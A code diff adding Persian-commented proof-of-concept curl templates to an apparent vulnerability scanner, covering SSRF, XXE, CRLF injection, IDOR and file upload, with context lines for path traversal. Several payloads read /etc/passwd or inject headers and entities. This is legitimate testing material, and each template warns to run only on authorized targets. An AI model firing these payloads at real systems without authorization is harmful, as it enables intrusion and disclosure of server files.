@@ -106,6 +106,47 @@ curl -s --get --data-urlencode "{param}=../../../../etc/passwd" "{target}" | gre
 curl -s -H 'X-Forwarded-Host: shadowscan-probe.example' "{target}" | grep shadowscan-probe.example
 curl -s -H 'Host: shadowscan-probe.example' "{target}" | grep shadowscan-probe.example
 """,
+    "CWE-918": """# PoC — SSRF (CWE-918)
+# هدف: {target}   پارامتر: {param}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+# ۱) یک listener روی ماشین خودتان باز کنید: python3 -m http.server 8000
+# ۲) آدرس آن را تزریق کنید و لاگ listener را ببینید:
+curl -s --get --data-urlencode "{param}=http://<your-ip>:8000/ssrf-test" "{target}"
+# ۳) فایل محلی (اگر scheme file مجاز باشد):
+curl -s --get --data-urlencode "{param}=file:///etc/passwd" "{target}" | grep root:
+""",
+    "CWE-611": """# PoC — XXE (CWE-611)
+# هدف: {target}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+curl -s -X POST "{target}" -H 'Content-Type: application/xml' --data-binary '<?xml version="1.0"?><!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><foo>&xxe;</foo>'
+""",
+    "CWE-93": """# PoC — CRLF Injection (CWE-93)
+# هدف: {target}   پارامتر: {param}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+curl -s -i "{target}&{param}=x%0d%0aX-ShadowScan-Probe:%201" | grep -i x-shadowscan-probe
+""",
+    "CWE-639": """# PoC — IDOR (CWE-639)
+# هدف: {target}   پارامتر: {param}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+# با حساب کاربر A وارد شوید، سپس شناسه‌ی شیء کاربر B را بخواهید:
+curl -s -b cookies.txt "{target}" | grep -o '"owner" *: *"[^"]*"'
+curl -s -b cookies.txt "{target}" | sed 's/{param}=<id-A>/{param}=<id-B>/' | grep -o '"owner" *: *"[^"]*"'
+""",
+    "CWE-434": """# PoC — Unrestricted File Upload (CWE-434)
+# هدف: {target}
+# هشدار: فقط روی نمونه مجاز اجرا کنید.
+
+# ۱) یک فایل متن ساده با پسوند اجرایی بسازید (بدون کد)
+echo "probe" > probe.php
+# ۲) آپلود کنید و مسیر برگشتی را ببینید
+curl -s -F "file=@probe.php" "{target}"
+# ۳) اگر مسیر برگشت، آن را GET کنید
+curl -s "{target}/uploads/probe.php"
+""",
     "CWE-538": """# PoC — افشای فایل حساس
 # هدف: {target}
 # هشدار: فقط روی نمونه مجاز اجرا کنید.
